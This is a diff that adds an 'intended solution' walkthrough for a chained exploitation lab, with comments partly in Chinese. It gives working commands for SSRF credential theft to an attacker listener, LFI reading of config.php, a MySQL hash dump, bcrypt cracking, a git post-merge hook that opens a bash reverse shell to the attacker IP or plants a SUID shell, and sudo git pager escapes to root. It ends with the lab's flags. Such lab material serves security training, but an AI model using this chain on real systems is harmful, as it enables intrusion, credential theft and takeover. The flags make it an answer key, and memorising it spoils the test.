@@ -1,0 +1,288 @@
+================================================================================
+  INTENDED SOLUTION — CHAINED EXPLOITATION LAB
+  Target: 192.168.71.117   Attacker: 10.13.71.50
+================================================================================
+
+Attack Chain:
+  SSRF → SSH(auth) → LFI → MySQL → Crack bcrypt → SSH(james)
+  → Git post-merge hook → ava → sudo git → root
+
+================================================================================
+STEP 1 — SSRF: Steal Credentials via authURL (Port 5000)
+================================================================================
+
+# Flask app (/home/james/app/app.py) 的關鍵邏輯:
+#   1. POST /login 接收 authURL 參數 (hidden field, 預設 http://127.0.0.1:8081)
+#   2. App 對 authURL 發 GET request，帶 Authorization: Basic header
+#      內含硬編碼帳密 auth:SuperSecretPa55w0rd!
+#   3. 因為 authURL 可控 → SSRF，讓 app 把帳密送到我們的 server
+
+# Terminal 1 — 在 Kali 開 listener 接收帳密
+nc -lvnp 9999
+
+# Terminal 2 — 觸發 SSRF，把 authURL 指向我們
+curl -s -X POST "http://192.168.71.117:5000/login" \
+  -d "username=test&password=test&authURL=http://10.13.71.50:9999/"
+
+# nc listener 會收到類似這樣的 request:
+#   GET / HTTP/1.1
+#   Authorization: Basic YXV0aDpTdXBlclNlY3JldFBhNTV3MHJkIQ==
+#   ...
+
+# 解碼 Basic auth
+echo "YXV0aDpTdXBlclNlY3JldFBhNTV3MHJkIQ==" | base64 -d
+# 結果: auth:SuperSecretPa55w0rd!
+
+# 拿到的帳密:
+#   Username: auth
+#   Password: SuperSecretPa55w0rd!
+
+
+================================================================================
+STEP 2 — SSH as 'auth'
+================================================================================
+
+ssh auth@192.168.71.117
+# Password: SuperSecretPa55w0rd!
+
+# 登入後基本列舉
+id
+# uid=1002(auth) gid=1002(auth) groups=1002(auth)
+
+sudo -l
+# (需要密碼，auth 沒有 NOPASSWD sudo)
+
+ss -tlnp
+cat /etc/passwd | grep sh$
+ls /home/
+
+
+================================================================================
+STEP 3 — LFI: 讀取 config.php 拿 DB 帳密 (Port 80)
+================================================================================
+
+# 從 SSH session 內部打 LFI (或從外部也可以)
+curl -s "http://127.0.0.1/reserve.php?reservation=php://filter/convert.base64-encode/resource=config.php"
+
+# 解碼 base64 結果
+echo "PD9waHAKCiRzZXJ2ZXIgPSAibG9jYWxob3N0IjsKJERCVXNlciA9ICJwcm9kdWN0aW9uREJVc2VyIjsKJERCUGFzc3dvcmQgPSAicHJvZHVjdGlvbkRCUGFzc3dvcmQwISI7CiREQk5hbWUgPSAicHJvZHVjdGlvbiI7Cgp0cnl7CiAgICAkY29ubiA9IG15c3FsaV9jb25uZWN0KCRzZXJ2ZXIsICREQlVzZXIsICREQlBhc3N3b3JkLCAkREJOYW1lKTsKfQoKY2F0Y2ggKG15c3FsaV9zcWxfZXhjZXB0aW9uICRlKSB7CiAgICBlY2hvICJDb3VsZCBub3QgY29ubmVjdCIgLiAkZS0+Z2V0TWVzc2FnZSgpOwp9Cj8+" | base64 -d
+
+# 結果:
+#   $server = "localhost";
+#   $DBUser = "productionDBUser";
+#   $DBPassword = "productionDBPassword0!";
+#   $DBName = "production";
+
+
+================================================================================
+STEP 4 — MySQL: Dump bcrypt Hashes
+================================================================================
+
+mysql -u productionDBUser -p'productionDBPassword0!' -h 127.0.0.1 production -e 'SELECT * FROM users;'
+
+# 結果:
+# +----------+--------------------------------------------------------------+
+# | username | password                                                     |
+# +----------+--------------------------------------------------------------+
+# | james    | $2a$12$xkBkekThPZCGr4HdQeTZWOVw9ii9WYM/MgD52V7sSXukjKj/7QPnO |
+# +----------+--------------------------------------------------------------+
+
+# 把 hash 存到 Kali 上準備破解
+
+
+================================================================================
+STEP 5 — Crack bcrypt Hash (james)
+================================================================================
+
+# 在 Kali 上操作
+
+# 存 hash 到檔案
+echo '$2a$12$xkBkekThPZCGr4HdQeTZWOVw9ii9WYM/MgD52V7sSXukjKj/7QPnO' > james_hash.txt
+
+# 方法 A: hashcat — bcrypt mode 3200, rule-based
+hashcat -m 3200 james_hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -o james_cracked.txt
+
+# 方法 B: John the Ripper (bcrypt 通常 john 更快)
+john --wordlist=/usr/share/wordlists/rockyou.txt --rules=best64 james_hash.txt
+
+# 查看結果
+hashcat -m 3200 james_hash.txt --show
+john --show james_hash.txt
+
+# 如果 best64 不行，試其他規則:
+hashcat -m 3200 james_hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/d3ad0ne.rule
+john --wordlist=/usr/share/wordlists/rockyou.txt --rules james_hash.txt
+
+# 破解出的密碼用於下一步
+
+
+================================================================================
+STEP 6 — Lateral Movement: SSH/su as 'james'
+================================================================================
+
+# 從 auth 的 SSH session
+su - james
+# Password: <cracked_password>
+
+# 或直接 SSH
+ssh james@192.168.71.117
+# Password: <cracked_password>
+
+# 列舉
+id
+# uid=1001(james) gid=1001(james) groups=1001(james)
+
+ls -la /opt/TestingRepo/
+ls -la /opt/TestingRepo/.git/hooks/
+
+
+================================================================================
+STEP 7 — Git Post-Merge Hook → Escalate to 'ava'
+================================================================================
+
+# /opt/TestingRepo/ 由 ava 擁有，有 ACL (drwxrwxr-x+)
+# /root/TestingRepo/ 是 remote bare repo
+# 目標: 寫 post-merge hook，觸發後以 ava 身份執行
+
+# 查看 ACL
+getfacl /opt/TestingRepo/
+getfacl /opt/TestingRepo/.git/hooks/
+
+# 查看 remote
+cd /opt/TestingRepo
+git remote -v
+
+# 寫惡意 post-merge hook (reverse shell 回 Kali)
+cat > /opt/TestingRepo/.git/hooks/post-merge << 'HOOKEOF'
+#!/bin/bash
+bash -i >& /dev/tcp/10.13.71.50/7777 0>&1
+HOOKEOF
+chmod +x /opt/TestingRepo/.git/hooks/post-merge
+
+# 或 SUID bash 版本
+cat > /opt/TestingRepo/.git/hooks/post-merge << 'HOOKEOF'
+#!/bin/bash
+cp /bin/bash /tmp/ava_bash
+chmod u+s /tmp/ava_bash
+HOOKEOF
+chmod +x /opt/TestingRepo/.git/hooks/post-merge
+
+# 在 Kali 上開 listener (如果用 reverse shell 版本)
+# nc -lvnp 7777
+
+# 觸發 merge — 需要讓 /opt/TestingRepo 有東西可 merge
+# 方法: 修改 remote (/root/TestingRepo)，然後在 /opt/TestingRepo 做 git pull
+
+# 如果 james 能存取 /root/TestingRepo (透過 auth 的 SSH 或其他方式):
+cd /root/TestingRepo
+git checkout -b trigger
+echo "trigger merge" > trigger.txt
+git add . && git commit -m "trigger"
+git checkout main  # or master
+git merge trigger
+
+# 然後在 /opt/TestingRepo:
+cd /opt/TestingRepo
+git pull
+
+# post-merge hook 觸發 → 以 ava 身份執行
+# 如果用 SUID bash:
+/tmp/ava_bash -p
+id
+# uid=1001(james) euid=1003(ava) ...
+
+# 確認身份
+whoami
+
+
+================================================================================
+STEP 8 — Sudo Git → Root
+================================================================================
+
+# 以 ava 身份 (ava 有 sudo NOPASSWD: /usr/bin/git)
+
+# 方法 A: git help → pager escape (最簡單)
+sudo /usr/bin/git help config
+# 在 pager 裡輸入:
+!/bin/bash
+# → root shell
+
+# 方法 B: git log pager escape
+sudo /usr/bin/git -C /tmp log
+!/bin/sh
+
+# 方法 C: git diff pager escape
+sudo /usr/bin/git diff
+!/bin/sh
+
+# 方法 D: 自建 repo + pre-commit hook
+cd /tmp && mkdir pwn && cd pwn
+git init
+echo x > x.txt && git add .
+cat > .git/hooks/pre-commit << 'HOOKEOF'
+#!/bin/bash
+/bin/bash
+HOOKEOF
+chmod +x .git/hooks/pre-commit
+sudo /usr/bin/git commit -m "root"
+# → root shell
+
+# 方法 E: git config core.pager
+sudo /usr/bin/git -c core.pager='/bin/bash' log
+
+
+================================================================================
+STEP 9 — Capture Flags
+================================================================================
+
+# Root flag
+cat /root/proof.txt
+# 8b4524b69917fbef38ad893f1046049f
+
+# User flag
+cat /home/ava/local.txt
+# bab5c50fa70837290973f3d1669e0dcf
+
+# Proof
+whoami && id && hostname && ip addr
+
+
+================================================================================
+SUMMARY — INTENDED ATTACK CHAIN
+================================================================================
+
+1. RECON
+   nmap → ports 22, 80, 5000
+
+2. SSRF (port 5000)
+   POST /login with authURL=http://ATTACKER:9999/
+   → Flask app 發 GET 帶 Authorization: Basic header
+   → 攔截解碼: auth:SuperSecretPa55w0rd!
+
+3. SSH as auth
+   ssh auth@TARGET (password: SuperSecretPa55w0rd!)
+
+4. LFI (port 80)
+   reserve.php?reservation=php://filter/...base64.../resource=config.php
+   → DB creds: productionDBUser / productionDBPassword0!
+
+5. MySQL dump
+   → james 的 bcrypt hash: $2a$12$xkBkek...
+
+6. Crack bcrypt
+   hashcat -m 3200 / john --rules=best64
+   → james 的密碼
+
+7. su james / SSH as james
+
+8. Git post-merge hook
+   寫惡意 hook 到 /opt/TestingRepo/.git/hooks/post-merge
+   觸發 git pull → hook 以 ava 身份執行
+
+9. sudo git → root
+   ava 有 (ALL:ALL) NOPASSWD: /usr/bin/git
+   → sudo git help config → !/bin/bash → root
+
+10. Flags
+    /root/proof.txt → 8b4524b69917fbef38ad893f1046049f
+    /home/ava/local.txt → bab5c50fa70837290973f3d1669e0dcf
